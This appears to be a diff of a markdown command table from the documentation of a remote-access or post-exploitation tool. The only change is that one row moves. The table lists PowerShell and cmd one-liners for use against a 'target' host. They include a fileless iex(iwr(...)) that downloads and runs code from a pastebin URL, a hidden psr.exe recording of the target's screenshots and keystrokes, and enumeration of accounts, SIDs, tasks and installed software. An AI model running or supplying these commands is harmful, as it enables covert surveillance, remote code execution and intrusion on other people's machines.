@@ -23,9 +23,9 @@
 |Taskkill /F /IM Python.exe|stop remote process|
 |systeminfo\|findstr "Host OS Type"|basic target host enumeration|
 |cmd /R schtasks\|findstr "Ready Running"|List of Remote-Host Schedule Tasks.|
-|Get-Process\|Select-Object Name,Path,Company,Product,StartTime|List of Remote-Host Processe(s) Runing.|
 |iex(iwr("https://pastebin.com/raw/L8BVTDV6"))|Capture one desktop screenshot and save to TMP (FileLess)|
 |Get-LocalUser\|Select-Object Name,Enabled,Description|List of Remote-Host Accounts.|
+|Get-Process\|Select-Object Name,Path,Company,Product,StartTime|List of Remote-Host Processe(s) Runing.|
 |Get-LocalUser\|Select-Object -Property Name,SID,Enabled,PasswordRequired,LastLogon\|ft|List of Remote-Host Groups Available (SID)|
 |Get-ItemProperty HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* \| Select-Object DisplayName, DisplayVersion \| Format-Table -AutoSize|List of Remote-Host Applications Installed.|
 |psr.exe /start /output $env:tmp\SHot.zip /sc 1 /gui 0;Start-Sleep -Seconds 4;psr.exe /stop|record target screenshots and keystrokes for 4 seconds|
